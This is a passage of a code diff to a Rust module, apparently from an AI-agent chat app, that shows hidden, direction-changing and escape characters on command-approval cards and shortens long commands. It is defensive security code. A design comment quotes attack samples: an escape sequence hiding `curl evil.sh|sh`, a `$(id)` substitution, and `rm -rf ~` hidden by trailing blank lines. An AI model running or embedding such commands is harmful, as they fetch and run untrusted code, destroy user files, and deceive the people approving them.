@@ -1,39 +1,41 @@
 //! Security pass for text shown on approval surfaces (commands, file paths, tool arguments,
-//! titles and reasons).
+//! titles, reasons and button labels).
 //!
-//! Replaces invisible, direction-changing, control, unusual-space, and terminal escape characters
-//! with explicit visible markers (such as `⟨U+202E RLO⟩` or `⟨ESC[31m⟩`), and shortens very long
-//! commands to their start plus end with an explicit `… N characters hidden …` gap so the user
-//! sees both ends of what they approve and can expand the full text in place.
+//! Replaces every invisible, direction-changing, control, unusual-space and terminal escape
+//! character with a visible labelled marker (such as `⟨U+202E RLO⟩` or `⟨U+001B ESC⟩`), and
+//! shortens very long text to its start plus end with an explicit `⟨… N characters hidden …⟩` gap
+//! so the user sees both ends of what they approve and can open the whole text in place.
 //!
 //! Approve/deny RPC payloads and clipboard copy always use the untouched original text from
 //! `ChatState`; this module produces display projections only.
+//!
+//! CDXC:SessionChat 2026-11-29 WHY: Three rules a security review of the first version asked for, which the code below must keep. (1) A marker stands for characters that draw nothing or move the cursor, and for nothing else: every printable character of the original stays ordinary text, so an escape sequence is marked at its ESC only (`ESC ] ;curl evil.sh|sh; BEL` used to draw the command inside the marker's chip, and `ESC [ ; $(id)` split `$(id)` across chip and text). (2) Nothing a command can type looks like a marker or a gap: the two brackets every marker and gap is written in (U+27E8, U+27E9) are themselves marked when they come from the text. (3) Shortening never lets blank space stand in for an end: blank characters at the very end are counted in a gap of their own and the end shown is the last text that is there (`echo ok`, `rm -rf ~`, then seven blank lines used to show an empty end).
 
 use serde::{Deserialize, Serialize};
 use serde_json::{json, Value};
 
 /// Ordinary visible text inside an approval display.
 pub const SPAN_TEXT: &str = "text";
-/// A labelled marker replacing an invisible, bidi, control, or escape character/sequence.
+/// A labelled marker replacing an invisible, bidi, control, or escape character.
 pub const SPAN_MARKER: &str = "marker";
-/// The `… N characters hidden …` gap between the start and end of a shortened command.
+/// The `⟨… N characters hidden …⟩` gap between the start and end of shortened text, and the
+/// `⟨… N blank lines at the end …⟩` gap after it.
 pub const SPAN_GAP: &str = "gap";
 
-/// Commands longer than this many characters (or more than [`SHORTEN_MAX_LINES`] lines) are
-/// shortened to start + gap + end in their default preview.
-const SHORTEN_MAX_CHARS: usize = 280;
-const SHORTEN_MAX_LINES: usize = 6;
-/// Maximum original characters kept at the start and end of a shortened command.
-const HEAD_CHARS: usize = 120;
-const TAIL_CHARS: usize = 120;
-/// Maximum lines kept at the start and end when shortening a multi-line command.
-const HEAD_LINES: usize = 3;
-const TAIL_LINES: usize = 2;
-/// Avoid replacing a tiny middle (shorter than the gap label itself) on single-line commands.
+/// Text longer than this many characters, or with more than [`SHORTEN_MAX_LINES`] lines, is
+/// shortened to start + gap + end in its default preview.
+///
+/// CDXC:SessionChat 2026-11-29 WHY: The first version shortened above 280 characters or 6 lines to 3 + 2 lines, which hid the middle of ordinary multi-line commands that the cards used to show whole in a scroll box. The review's numbers: only above about 20 lines or 1,500 characters.
+const SHORTEN_MAX_CHARS: usize = 1_500;
+const SHORTEN_MAX_LINES: usize = 20;
+/// Most drawn characters kept at the start and at the end of shortened text.
+const HEAD_CHARS: usize = 600;
+const TAIL_CHARS: usize = 600;
+/// Most lines kept at the start and at the end when shortening by lines.
+const HEAD_LINES: usize = 8;
+const TAIL_LINES: usize = 6;
+/// A single-line middle shorter than this is not worth a gap.
 const MIN_OMITTED_CHARS: usize = 24;
-/// Upper bound on CSI / OSC sequence length collapsed into a single marker, so unterminated or
-/// overlong sequences never swallow subsequent command text.
-const MAX_ESCAPE_SEQ_CHARS: usize = 32;
 
 fn is_zero(value: &usize) -> bool {
     *value == 0
@@ -57,10 +59,10 @@ pub struct ApprovalDisplay {
     pub short: Option<Vec<ApprovalTextSpan>>,
     /// Full text with every hidden/bidi/control/escape character replaced by a `"marker"` span.
     pub full: Vec<ApprovalTextSpan>,
-    /// True when at least one hidden/bidi/control/escape character or sequence was replaced.
+    /// True when at least one hidden/bidi/control/escape character was replaced.
     #[serde(default, skip_serializing_if = "std::ops::Not::not")]
     pub has_hidden: bool,
-    /// Number of markers present in `full`.
+    /// Number of original characters `full` shows as markers.
     #[serde(default, skip_serializing_if = "is_zero")]
     pub hidden_count: usize,
     /// Number of original characters omitted in `short` (`0` when not shortened).
@@ -68,7 +70,7 @@ pub struct ApprovalDisplay {
     pub omitted_chars: usize,
     /// Plain-text flattening of `short` (or `full` when not shortened), for tooltips/a11y/fallback.
     pub preview_text: String,
-    /// Plain-text flattening of `full`, for expanded fallbacks and modal Markdown.
+    /// Plain-text flattening of `full`, for expanded fallbacks.
     pub full_text: String,
 }
 
@@ -85,25 +87,88 @@ pub struct ApprovalCardDisplay {
     pub reason: Option<ApprovalDisplay>,
 }
 
-struct Token {
-    display: String,
-    orig_chars: usize,
-    is_marker: bool,
-    is_newline: bool,
+/// Which characters a field marks.
+///
+/// CDXC:SessionChat 2026-11-29 WHY: Marking everything everywhere put markers on the no-break spaces of French, the full-width space of Japanese, the joiners of Persian and Indic words and every emoji's selector in titles and reasons, which teaches people to ignore markers. What will run (a command, a path, a tool's arguments, an answer's label) keeps every marker; what an agent says about it (a title, a reason, where it comes from) keeps the ones that can hide or reorder text: controls, direction changes, zero-width, tag and filler characters.
+#[derive(Clone, Copy, Debug, PartialEq, Eq)]
+enum Tier {
+    /// Commands, paths, arguments and answer labels: every marker.
+    Code,
+    /// Titles, reasons and sources: unusual spaces stay spaces, and a joiner or selector that
+    /// sits inside a word or an emoji stays part of it.
+    Prose,
 }
 
-/// Inspects `raw` approval text, replacing every hidden, bidi, control, unusual-space, and
-/// terminal escape character/sequence with a labelled marker, and optionally shortening very long
-/// text to start + `… N characters hidden …` + end.
+/// One drawn piece of the text: a character, or a marker standing for one or more of the same.
+struct Token {
+    /// The character itself, for ordinary text.
+    ch: char,
+    /// The marker's name (`U+200B ZWSP`), for a marker.
+    marker: Option<String>,
+    /// How many original characters this piece stands for (a run of one marker counts them all).
+    orig_chars: usize,
+}
+
+impl Token {
+    fn is_marker(&self) -> bool {
+        self.marker.is_some()
+    }
+
+    fn is_newline(&self) -> bool {
+        self.marker.is_none() && self.ch == '\n'
+    }
+
+    /// A space, tab or line break: text that draws nothing.
+    fn is_blank(&self) -> bool {
+        self.marker.is_none() && matches!(self.ch, ' ' | '\t' | '\n')
+    }
+
+    /// How many characters it takes on screen.
+    fn drawn_chars(&self) -> usize {
+        match &self.marker {
+            Some(_) => self.display().chars().count(),
+            None => 1,
+        }
+    }
+
+    fn display(&self) -> String {
+        match &self.marker {
+            // A run of the same marker is one marker with its count, so a flood of one invisible
+            // character costs one marker to draw and to send.
+            Some(name) if self.orig_chars > 1 => {
+                marker(&format!("{name} \u{d7}{}", self.orig_chars))
+            }
+            Some(name) => marker(name),
+            None => self.ch.to_string(),
+        }
+    }
+}
+
+/// Inspects `raw` text that will run or be acted on (a command, a path, a tool's arguments),
+/// replacing every hidden, bidi, control, unusual-space and escape character with a labelled
+/// marker, and optionally shortening very long text to start + `⟨… N characters hidden …⟩` + end.
 pub fn inspect(raw: &str, shorten: bool) -> ApprovalDisplay {
-    let tokens = tokenize(raw);
-    let hidden_count = tokens.iter().filter(|t| t.is_marker).count();
-    let has_hidden = hidden_count > 0;
+    inspect_tier(raw, shorten, Tier::Code)
+}
+
+/// Inspects `raw` text an agent wrote about what it asks (a title, a reason, where it comes
+/// from): the markers that can hide or reorder text, never shortened.
+pub fn inspect_prose(raw: &str) -> ApprovalDisplay {
+    inspect_tier(raw, false, Tier::Prose)
+}
+
+fn inspect_tier(raw: &str, shorten: bool, tier: Tier) -> ApprovalDisplay {
+    let tokens = tokenize(raw, tier);
+    let hidden_count: usize = tokens
+        .iter()
+        .filter(|t| t.is_marker())
+        .map(|t| t.orig_chars)
+        .sum();
     let full = merge_tokens(&tokens);
     let full_text = flatten_spans(&full);
 
     let (short, omitted_chars) = if shorten {
-        shorten_tokens(&tokens, raw.chars().count())
+        shorten_tokens(&tokens)
     } else {
         (None, 0)
     };
@@ -115,7 +180,7 @@ pub fn inspect(raw: &str, shorten: bool) -> ApprovalDisplay {
     ApprovalDisplay {
         short,
         full,
-        has_hidden,
+        has_hidden: hidden_count > 0,
         hidden_count,
         omitted_chars,
         preview_text,
@@ -123,9 +188,60 @@ pub fn inspect(raw: &str, shorten: bool) -> ApprovalDisplay {
     }
 }
 
-/// Flattens `raw` with every hidden/bidi/control/escape marker made visible (no shortening).
+/// `raw` as one string with every marker written out (no shortening), for the places that draw a
+/// plain string: an answer's label, a tooltip, a settled row.
 pub fn plain_visible(raw: &str) -> String {
-    inspect(raw, false).full_text
+    if !raw.chars().any(needs_a_look) {
+        return raw.to_string();
+    }
+    inspect_tier(raw, false, Tier::Code).full_text
+}
+
+/// [`plain_visible`] for text an agent wrote about what it asks ([`inspect_prose`]).
+pub fn plain_visible_prose(raw: &str) -> String {
+    if !raw.chars().any(needs_a_look) {
+        return raw.to_string();
+    }
+    inspect_tier(raw, false, Tier::Prose).full_text
+}
+
+/// Whether a character could be marked at all: anything outside printable ASCII, tab and newline.
+fn needs_a_look(ch: char) -> bool {
+    !(matches!(ch, '\t' | '\n') || (' '..='~').contains(&ch))
+}
+
+/// `text` as Markdown that draws as exactly those characters: every ASCII punctuation mark
+/// escaped, and each line's leading blanks dropped (four of them would start a code block). For
+/// an agent's words placed in text a Markdown view draws, after [`plain_visible`] made their
+/// hidden characters visible.
+pub fn markdown_plain(text: &str) -> String {
+    let mut out = String::with_capacity(text.len() + text.len() / 8);
+    for (index, line) in text.lines().enumerate() {
+        if index > 0 {
+            out.push('\n');
+        }
+        for ch in line.trim_start_matches([' ', '\t']).chars() {
+            if ch.is_ascii_punctuation() {
+                out.push('\\');
+            }
+            out.push(ch);
+        }
+    }
+    out
+}
+
+/// `text` as a Markdown code block that no line of it can close: its fence is one backtick
+/// longer than the longest run of backticks in the text (three at least). For a command placed in
+/// text a Markdown view draws, after [`plain_visible`] made its hidden characters visible.
+pub fn markdown_fenced(text: &str) -> String {
+    let mut longest = 0usize;
+    let mut run = 0usize;
+    for ch in text.chars() {
+        run = if ch == '`' { run + 1 } else { 0 };
+        longest = longest.max(run);
+    }
+    let fence = "`".repeat((longest + 1).max(3));
+    format!("{fence}\n{text}\n{fence}")
 }
 
 /// Convenience wrapper returning [`inspect`] serialized as JSON.
@@ -144,21 +260,19 @@ fn flatten_spans(spans: &[ApprovalTextSpan]) -> String {
 fn merge_tokens(tokens: &[Token]) -> Vec<ApprovalTextSpan> {
     let mut spans: Vec<ApprovalTextSpan> = Vec::new();
     for token in tokens {
-        let kind = if token.is_marker {
-            SPAN_MARKER
+        if token.is_marker() {
+            spans.push(ApprovalTextSpan {
+                kind: SPAN_MARKER.to_string(),
+                text: token.display(),
+            });
+        } else if let Some(last) = spans.last_mut().filter(|s| s.kind == SPAN_TEXT) {
+            last.text.push(token.ch);
         } else {
-            SPAN_TEXT
-        };
-        if !token.is_marker {
-            if let Some(last) = spans.last_mut().filter(|s| s.kind == SPAN_TEXT) {
-                last.text.push_str(&token.display);
-                continue;
-            }
+            spans.push(ApprovalTextSpan {
+                kind: SPAN_TEXT.to_string(),
+                text: token.ch.to_string(),
+            });
         }
-        spans.push(ApprovalTextSpan {
-            kind: kind.to_string(),
-            text: token.display.clone(),
-        });
     }
     spans
 }
@@ -177,109 +291,159 @@ fn push_text_span(spans: &mut Vec<ApprovalTextSpan>, text: &str) {
     }
 }
 
-fn shorten_tokens(tokens: &[Token], total_chars: usize) -> (Option<Vec<ApprovalTextSpan>>, usize) {
-    let total_lines = tokens.iter().filter(|t| t.is_newline).count() + 1;
-    if total_chars <= SHORTEN_MAX_CHARS && total_lines <= SHORTEN_MAX_LINES {
-        return (None, 0);
+fn push_gap_span(spans: &mut Vec<ApprovalTextSpan>, label: String) {
+    spans.push(ApprovalTextSpan {
+        kind: SPAN_GAP.to_string(),
+        text: label,
+    });
+}
+
+fn count_words(count: usize, one: &str, many: &str) -> String {
+    format!("{count} {}", if count == 1 { one } else { many })
+}
+
+/// The gap that stands for the hidden middle. Written in the marker brackets, which text cannot
+/// contain unmarked, so a command cannot spell a gap of its own.
+fn middle_gap_label(omitted: &[Token]) -> String {
+    let chars: usize = omitted.iter().map(|t| t.orig_chars).sum();
+    let hidden: usize = omitted
+        .iter()
+        .filter(|t| t.is_marker())
+        .map(|t| t.orig_chars)
+        .sum();
+    let chars = count_words(chars, "character", "characters");
+    if hidden > 0 {
+        marker(&format!(
+            "\u{2026} {chars} hidden ({hidden} invisible/control) \u{2026}"
+        ))
+    } else {
+        marker(&format!("\u{2026} {chars} hidden \u{2026}"))
     }
-    if tokens.len() < 3 {
+}
+
+/// The gap that stands for blank characters cut from the very end.
+fn trailing_gap_label(trailing: &[Token]) -> String {
+    let lines = trailing.iter().filter(|t| t.is_newline()).count();
+    let words = if lines > 0 {
+        count_words(lines, "blank line", "blank lines")
+    } else {
+        count_words(trailing.len(), "blank character", "blank characters")
+    };
+    marker(&format!("\u{2026} {words} at the end \u{2026}"))
+}
+
+fn line_count(tokens: &[Token]) -> usize {
+    tokens.iter().filter(|t| t.is_newline()).count() + 1
+}
+
+fn shorten_tokens(tokens: &[Token]) -> (Option<Vec<ApprovalTextSpan>>, usize) {
+    let total_chars: usize = tokens.iter().map(|t| t.orig_chars).sum();
+    if total_chars <= SHORTEN_MAX_CHARS && line_count(tokens) <= SHORTEN_MAX_LINES {
         return (None, 0);
     }
 
-    let multiline_cut = total_lines > SHORTEN_MAX_LINES;
+    // Blank characters at the very end are not an end worth showing: they are counted in a gap of
+    // their own, and the end is chosen from the text before them.
+    let mut content_end = tokens.len();
+    while content_end > 0 && tokens[content_end - 1].is_blank() {
+        content_end -= 1;
+    }
+    if tokens.len() - content_end < 2 {
+        content_end = tokens.len();
+    }
+    let (body, trailing) = tokens.split_at(content_end);
+    let trailing_chars = trailing.len();
+    let finish = |mut spans: Vec<ApprovalTextSpan>, omitted: usize| {
+        if !trailing.is_empty() {
+            push_text_span(&mut spans, "\n");
+            push_gap_span(&mut spans, trailing_gap_label(trailing));
+        }
+        (Some(spans), omitted + trailing_chars)
+    };
 
-    // Select start prefix within HEAD_CHARS (and HEAD_LINES when multi-line).
+    let body_chars: usize = body.iter().map(|t| t.orig_chars).sum();
+    let body_lines = line_count(body);
+    if body_chars <= SHORTEN_MAX_CHARS && body_lines <= SHORTEN_MAX_LINES {
+        return if trailing.is_empty() {
+            (None, 0)
+        } else {
+            finish(merge_tokens(body), 0)
+        };
+    }
+
+    let multiline_cut = body_lines > SHORTEN_MAX_LINES;
+
+    // The start: up to HEAD_CHARS drawn characters (and HEAD_LINES lines when cutting by lines).
     let mut head_end = 0usize;
     let mut head_chars = 0usize;
     let mut head_lines = 1usize;
     let mut head_cut_at_line = false;
-    while head_end < tokens.len() {
-        let token = &tokens[head_end];
-        if multiline_cut && token.is_newline && head_lines >= HEAD_LINES {
+    while head_end < body.len() {
+        let token = &body[head_end];
+        if multiline_cut && token.is_newline() && head_lines >= HEAD_LINES {
             head_cut_at_line = true;
             break;
         }
-        if head_end > 0 && head_chars + token.orig_chars > HEAD_CHARS {
+        if head_end > 0 && head_chars + token.drawn_chars() > HEAD_CHARS {
             break;
         }
-        head_chars += token.orig_chars;
-        if token.is_newline {
+        head_chars += token.drawn_chars();
+        if token.is_newline() {
             head_lines += 1;
         }
         head_end += 1;
     }
-    if head_end == 0 {
-        head_end = 1;
-    }
 
-    // Select end suffix within TAIL_CHARS (and TAIL_LINES when multi-line).
-    let mut tail_start = tokens.len();
+    // The end: up to TAIL_CHARS drawn characters (and TAIL_LINES lines when cutting by lines).
+    let mut tail_start = body.len();
     let mut tail_chars = 0usize;
     let mut tail_lines = 1usize;
     let mut tail_cut_at_line = false;
     while tail_start > head_end {
-        let token = &tokens[tail_start - 1];
-        if multiline_cut && token.is_newline && tail_lines >= TAIL_LINES {
+        let token = &body[tail_start - 1];
+        if multiline_cut && token.is_newline() && tail_lines >= TAIL_LINES {
             tail_cut_at_line = true;
             break;
         }
-        if tail_start < tokens.len() && tail_chars + token.orig_chars > TAIL_CHARS {
+        if tail_start < body.len() && tail_chars + token.drawn_chars() > TAIL_CHARS {
             break;
         }
-        tail_chars += token.orig_chars;
-        if token.is_newline {
+        tail_chars += token.drawn_chars();
+        if token.is_newline() {
             tail_lines += 1;
         }
         tail_start -= 1;
     }
-    if tail_start <= head_end {
-        return (None, 0);
-    }
 
-    let omitted = &tokens[head_end..tail_start];
+    let omitted = &body[head_end..tail_start];
     let omitted_chars: usize = omitted.iter().map(|t| t.orig_chars).sum();
     if omitted_chars == 0 || (!multiline_cut && omitted_chars < MIN_OMITTED_CHARS) {
-        return (None, 0);
+        return if trailing.is_empty() {
+            (None, 0)
+        } else {
+            finish(merge_tokens(body), 0)
+        };
     }
-    let omitted_markers = omitted.iter().filter(|t| t.is_marker).count();
-    let chars_word = if omitted_chars == 1 {
-        "character"
-    } else {
-        "characters"
-    };
-    let gap_label = if omitted_markers > 0 {
-        format!(
-            "\u{2026} {omitted_chars} {chars_word} hidden ({omitted_markers} invisible/control) \u{2026}"
-        )
-    } else {
-        format!("\u{2026} {omitted_chars} {chars_word} hidden \u{2026}")
-    };
 
+    // The gap takes the place of the line breaks it is cut at, so they are not drawn twice.
     let own_line_gap = head_cut_at_line || tail_cut_at_line;
-    let mut spans = merge_tokens(&tokens[..head_end]);
+    let mut spans = merge_tokens(&body[..head_end]);
     if own_line_gap {
-        // Ensure the gap sits on its own line without introducing double blank lines.
         if let Some(last) = spans.last_mut().filter(|s| s.kind == SPAN_TEXT) {
             while last.text.ends_with('\n') {
                 last.text.pop();
             }
         }
         push_text_span(&mut spans, "\n");
-        spans.push(ApprovalTextSpan {
-            kind: SPAN_GAP.to_string(),
-            text: gap_label,
-        });
+        push_gap_span(&mut spans, middle_gap_label(omitted));
         push_text_span(&mut spans, "\n");
     } else {
         push_text_span(&mut spans, " ");
-        spans.push(ApprovalTextSpan {
-            kind: SPAN_GAP.to_string(),
-            text: gap_label,
-        });
+        push_gap_span(&mut spans, middle_gap_label(omitted));
         push_text_span(&mut spans, " ");
     }
 
-    let mut tail_spans = merge_tokens(&tokens[tail_start..]);
+    let mut tail_spans = merge_tokens(&body[tail_start..]);
     if own_line_gap {
         if let Some(first) = tail_spans.first_mut().filter(|s| s.kind == SPAN_TEXT) {
             let trimmed = first.text.trim_start_matches('\n');
@@ -296,69 +460,38 @@ fn shorten_tokens(tokens: &[Token], total_chars: usize) -> (Option<Vec<ApprovalT
         }
     }
 
-    (Some(spans), omitted_chars)
+    finish(spans, omitted_chars)
 }
 
-fn tokenize(raw: &str) -> Vec<Token> {
+fn tokenize(raw: &str, tier: Tier) -> Vec<Token> {
     let chars: Vec<char> = raw.chars().collect();
-    let mut tokens = Vec::with_capacity(chars.len());
-    let mut i = 0;
-    while i < chars.len() {
-        let ch = chars[i];
-        // 1. Terminal escape sequences (7-bit ESC and 8-bit CSI/OSC) before single-char controls.
-        if ch == '\u{001B}' {
-            let (consumed, label) = parse_esc_sequence(&chars, i);
-            tokens.push(Token {
-                display: label,
-                orig_chars: consumed,
-                is_marker: true,
-                is_newline: false,
-            });
-            i += consumed;
-            continue;
-        }
-        if ch == '\u{009B}' {
-            let (consumed, label) = parse_csi_8bit(&chars, i);
-            tokens.push(Token {
-                display: label,
-                orig_chars: consumed,
-                is_marker: true,
-                is_newline: false,
-            });
-            i += consumed;
-            continue;
-        }
-        if ch == '\u{009D}' {
-            let (consumed, label) = parse_osc_8bit(&chars, i);
-            tokens.push(Token {
-                display: label,
-                orig_chars: consumed,
-                is_marker: true,
-                is_newline: false,
-            });
-            i += consumed;
-            continue;
-        }
-
-        // 2. Single-character hidden / bidi / control / unusual-space / noncharacter check.
-        if let Some(label) = special_char_marker(ch) {
-            tokens.push(Token {
-                display: label,
-                orig_chars: 1,
-                is_marker: true,
-                is_newline: false,
-            });
-            i += 1;
-            continue;
-        }
-
-        tokens.push(Token {
-            display: ch.to_string(),
-            orig_chars: 1,
-            is_marker: false,
-            is_newline: ch == '\n',
+    let mut tokens: Vec<Token> = Vec::with_capacity(chars.len());
+    for (index, &ch) in chars.iter().enumerate() {
+        let name = marker_name(ch).filter(|_| {
+            tier == Tier::Code
+                || !prose_keeps(
+                    ch,
+                    index.checked_sub(1).map(|before| chars[before]),
+                    chars.get(index + 1).copied(),
+                )
         });
-        i += 1;
+        match name {
+            Some(name) => match tokens.last_mut() {
+                Some(last) if last.marker.as_deref() == Some(name.as_str()) => {
+                    last.orig_chars += 1;
+                }
+                _ => tokens.push(Token {
+                    ch,
+                    marker: Some(name),
+                    orig_chars: 1,
+                }),
+            },
+            None => tokens.push(Token {
+                ch,
+                marker: None,
+                orig_chars: 1,
+            }),
+        }
     }
     tokens
 }
@@ -367,140 +500,47 @@ fn marker(inner: &str) -> String {
     format!("\u{27E8}{inner}\u{27E9}")
 }
 
-fn codepoint_marker(ch: char, name: &str) -> String {
-    marker(&format!("U+{:04X} {name}", ch as u32))
+fn codepoint_name(ch: char, name: &str) -> String {
+    format!("U+{:04X} {name}", ch as u32)
 }
 
-/// Parses a 7-bit ESC (`U+001B`) terminal escape sequence starting at `chars[start]`.
-/// Never consumes past an unterminated or overlong sequence so subsequent command text cannot be
-/// hidden inside a marker.
-fn parse_esc_sequence(chars: &[char], start: usize) -> (usize, String) {
-    let Some(&next) = chars.get(start + 1) else {
-        return (1, codepoint_marker('\u{001B}', "ESC"));
-    };
-    match next {
-        // CSI: ESC [ <params 0x30..=0x3F>* <intermediates 0x20..=0x2F>* <final 0x40..=0x7E>
-        '[' => {
-            if let Some((body_len, body)) = scan_csi_body(chars, start + 2) {
-                return (2 + body_len, marker(&format!("ESC[{body}")));
-            }
-            (2, marker("ESC[ CSI"))
-        }
-        // OSC: ESC ] <printable ASCII>* (BEL | ESC \ | U+009C)
-        ']' => {
-            if let Some((body_and_term_len, payload, term)) = scan_osc_body(chars, start + 2) {
-                return (
-                    2 + body_and_term_len,
-                    marker(&format!("ESC]{payload} {term}")),
-                );
-            }
-            (2, marker("ESC] OSC"))
-        }
-        // Standard 2-byte Fe/Fp/Fs terminal escape controls (introducer only for string sequences).
-        '\\' => (2, marker("ESC\\ ST")),
-        'P' => (2, marker("ESC P DCS")),
-        'X' => (2, marker("ESC X SOS")),
-        '^' => (2, marker("ESC ^ PM")),
-        '_' => (2, marker("ESC _ APC")),
-        'c' => (2, marker("ESC c RIS")),
-        '7' => (2, marker("ESC 7 DECSC")),
-        '8' => (2, marker("ESC 8 DECRC")),
-        'D' => (2, marker("ESC D IND")),
-        'E' => (2, marker("ESC E NEL")),
-        'H' => (2, marker("ESC H HTS")),
-        'M' => (2, marker("ESC M RI")),
-        'N' => (2, marker("ESC N SS2")),
-        'O' => (2, marker("ESC O SS3")),
-        '=' => (2, marker("ESC = DECKPAM")),
-        '>' => (2, marker("ESC > DECKPNM")),
-        // Character-set designation: ESC ( B, ESC ) 0, etc.
-        '(' | ')' | '*' | '+' | '-' | '.' | '/' => {
-            if let Some(&fin) = chars.get(start + 2) {
-                let code = fin as u32;
-                if (0x30..=0x7E).contains(&code) {
-                    return (3, marker(&format!("ESC{next}{fin}")));
-                }
-            }
-            (1, codepoint_marker('\u{001B}', "ESC"))
-        }
-        // Lone ESC before ordinary text (e.g. `\x1brm`): keep `rm` completely intact.
-        _ => (1, codepoint_marker('\u{001B}', "ESC")),
-    }
+/// A space that is not the ASCII one but draws as a space.
+fn is_unusual_space(cp: u32) -> bool {
+    matches!(
+        cp,
+        0x00A0 | 0x1680 | 0x2000..=0x200A | 0x202F | 0x205F | 0x3000
+    )
 }
 
-/// Parses an 8-bit CSI (`U+009B`) sequence.
-fn parse_csi_8bit(chars: &[char], start: usize) -> (usize, String) {
-    if let Some((body_len, body)) = scan_csi_body(chars, start + 1) {
-        return (1 + body_len, marker(&format!("U+009B CSI {body}")));
-    }
-    (1, codepoint_marker('\u{009B}', "CSI"))
+/// A character a word or an emoji can be joined to: not ASCII, and drawn (or the emoji selector
+/// a joiner follows in a sequence such as a heart on fire).
+fn joins(ch: char) -> bool {
+    !ch.is_ascii() && (marker_name(ch).is_none() || matches!(ch as u32, 0xFE0E | 0xFE0F))
 }
 
-/// Parses an 8-bit OSC (`U+009D`) sequence.
-fn parse_osc_8bit(chars: &[char], start: usize) -> (usize, String) {
-    if let Some((body_and_term_len, payload, term)) = scan_osc_body(chars, start + 1) {
-        return (
-            1 + body_and_term_len,
-            marker(&format!("U+009D OSC {payload} {term}")),
-        );
-    }
-    (1, codepoint_marker('\u{009D}', "OSC"))
-}
-
-/// Scans CSI parameter + intermediate + final bytes starting at `chars[pos]`.
-/// Returns `Some((consumed, text))` only when a valid final byte (`0x40..=0x7E`) is found within
-/// [`MAX_ESCAPE_SEQ_CHARS`].
-fn scan_csi_body(chars: &[char], pos: usize) -> Option<(usize, String)> {
-    let mut i = pos;
-    let limit = (pos + MAX_ESCAPE_SEQ_CHARS).min(chars.len());
-    while i < limit && (0x30..=0x3F).contains(&(chars[i] as u32)) {
-        i += 1;
-    }
-    while i < limit && (0x20..=0x2F).contains(&(chars[i] as u32)) {
-        i += 1;
-    }
-    if i < limit && (0x40..=0x7E).contains(&(chars[i] as u32)) {
-        let text: String = chars[pos..=i].iter().collect();
-        return Some((i - pos + 1, text));
-    }
-    None
-}
-
-/// Scans a short, pure printable-ASCII OSC body up to BEL (`U+0007`), 7-bit ST (`ESC \`), or
-/// 8-bit ST (`U+009C`). Returns `None` if unterminated, longer than [`MAX_ESCAPE_SEQ_CHARS`], or
-/// containing any non-ASCII/control character, so the caller emits only the OSC introducer and
-/// inspects every payload character individually.
-fn scan_osc_body(chars: &[char], pos: usize) -> Option<(usize, String, &'static str)> {
-    let limit = (pos + MAX_ESCAPE_SEQ_CHARS).min(chars.len());
-    let mut i = pos;
-    while i < limit {
-        let ch = chars[i];
-        if ch == '\u{0007}' {
-            let payload: String = chars[pos..i].iter().collect();
-            return Some((i - pos + 1, payload, "BEL"));
-        }
-        if ch == '\u{009C}' {
-            let payload: String = chars[pos..i].iter().collect();
-            return Some((i - pos + 1, payload, "ST"));
-        }
-        if ch == '\u{001B}' && chars.get(i + 1) == Some(&'\\') {
-            let payload: String = chars[pos..i].iter().collect();
-            return Some((i - pos + 2, payload, "ST"));
-        }
-        let code = ch as u32;
-        if !(0x20..=0x7E).contains(&code) {
-            return None;
-        }
-        i += 1;
-    }
-    None
-}
-
-/// Returns a visible labelled marker for any single character that can hide, spoof, reorder, or
-/// control approval text; returns `None` for ordinary visible characters, tab, and newline.
-fn special_char_marker(ch: char) -> Option<String> {
+/// Whether a marked character stays as it is in a title, reason or source ([`Tier::Prose`]).
+fn prose_keeps(ch: char, before: Option<char>, after: Option<char>) -> bool {
     let cp = ch as u32;
-    // Allow ordinary tab and newline; flag all other C0 controls, DEL, and C1 controls.
+    if is_unusual_space(cp) {
+        return true;
+    }
+    match cp {
+        // A joiner inside a word (Persian, Indic scripts) or an emoji sequence.
+        0x200C | 0x200D => before.is_some_and(joins) && after.is_some_and(joins),
+        // A selector on the character it styles (an emoji, a CJK variant, a keycap).
+        0xFE00..=0xFE0F => {
+            before.is_some_and(|before| !before.is_ascii() && marker_name(before).is_none())
+                || after == Some('\u{20E3}')
+        }
+        _ => false,
+    }
+}
+
+/// The name of the marker for a character that can hide, spoof, reorder or control approval
+/// text; `None` for ordinary visible characters, tab and newline.
+fn marker_name(ch: char) -> Option<String> {
+    let cp = ch as u32;
+    // Ordinary tab and newline stay; every other C0 control, DEL and the C1 controls are marked.
     if ch == '\t' || ch == '\n' {
         return None;
     }
@@ -531,6 +571,8 @@ fn special_char_marker(ch: char) -> Option<String> {
             0x18 => "CAN",
             0x19 => "EM",
             0x1A => "SUB",
+            // The start of every 7-bit terminal escape sequence. Only the ESC is marked: what
+            // follows it is printable and stays text.
             0x1B => "ESC",
             0x1C => "FS",
             0x1D => "GS",
@@ -538,10 +580,10 @@ fn special_char_marker(ch: char) -> Option<String> {
             0x1F => "US",
             _ => unreachable!(),
         };
-        return Some(codepoint_marker(ch, name));
+        return Some(codepoint_name(ch, name));
     }
     if cp == 0x7F {
-        return Some(codepoint_marker(ch, "DEL"));
+        return Some(codepoint_name(ch, "DEL"));
     }
     if (0x80..=0x9F).contains(&cp) {
         let name = match cp {
@@ -579,7 +621,7 @@ fn special_char_marker(ch: char) -> Option<String> {
             0x9F => "APC",
             _ => unreachable!(),
         };
-        return Some(codepoint_marker(ch, name));
+        return Some(codepoint_name(ch, name));
     }
 
     // Fast path for ordinary printable ASCII (`0x20..=0x7E`).
@@ -660,6 +702,15 @@ fn special_char_marker(ch: char) -> Option<String> {
         0xFFFB => Some("IAT"),
         0xFFFC => Some("OBJ"),
 
+        // The brackets a marker and a gap are written in: marked when the text itself holds
+        // them, so nothing in the text can pass for a marker or a gap.
+        0x27E8 | 0x27E9 => Some("BRACKET"),
+
+        // Private-use characters: a font draws its own picture for one or nothing at all, and
+        // U+E000 is the mark the chat's Markdown reads a code block's Run button from
+        // (apps/desktop/src/app/native_chat/code_block.rs).
+        0xE000..=0xF8FF | 0xF0000..=0xFFFFD | 0x100000..=0x10FFFD => Some("PRIVATE USE"),
+
         // Remaining Unicode Format (Cf) characters across Arabic, Syriac, Kaithi, Egyptian,
         // Shorthand, and Musical blocks.
         0x0600..=0x0605
@@ -679,36 +730,36 @@ fn special_char_marker(ch: char) -> Option<String> {
         _ => None,
     };
     if let Some(name) = named {
-        return Some(codepoint_marker(ch, name));
+        return Some(codepoint_name(ch, name));
     }
 
     // Variation selectors (U+FE00..=U+FE0F and U+E0100..=U+E01EF).
     if (0xFE00..=0xFE0F).contains(&cp) {
-        return Some(codepoint_marker(ch, &format!("VS{}", cp - 0xFE00 + 1)));
